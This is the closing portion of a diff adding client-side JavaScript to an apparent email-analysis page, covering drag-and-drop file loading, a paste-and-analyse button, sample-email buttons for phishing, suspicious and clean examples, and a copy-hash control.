+['dragleave','drop'].forEach(t=>dz.addEventListener(t,e=>{e.preventDefault();dz.classList.remove('over')}));
+dz.addEventListener('drop',e=>load(e.dataTransfer.files[0]));
+window.addEventListener('dragover',e=>e.preventDefault());window.addEventListener('drop',e=>e.preventDefault());
+$('#go').addEventListener('click',()=>{const t=$('#raw').value;if(!t.trim())return say('Paste the message source first.');run(t,'Pasted source')});
+document.querySelectorAll('[data-s]').forEach(b=>b.addEventListener('click',()=>run(window.EC.SAMPLES[b.dataset.s](),{phish:'Sample phishing email',sus:'Sample suspicious email',clean:'Sample clean email'}[b.dataset.s])));
+document.addEventListener('click',async e=>{const b=e.target.closest('[data-copy]');if(!b)return;try{await navigator.clipboard.writeText(b.dataset.copy);b.textContent='Copied'}catch(x){b.textContent='Copy failed'}setTimeout(()=>{b.textContent='Copy hash'},1600)});
+new MutationObserver(()=>{for(const c of document.querySelectorAll('.stack td:not([data-l])')){let i=0,p=c;while(p=p.previousElementSibling)i+=p.colSpan;c.dataset.l=c.closest('table').rows[0].cells[i]?.textContent||''}}).observe(document.body,{childList:true,subtree:true});
+run(window.EC.SAMPLES.phish(),'Sample phishing email (not a real message)');
+}
+}
+</script>
+</body>
+</html>
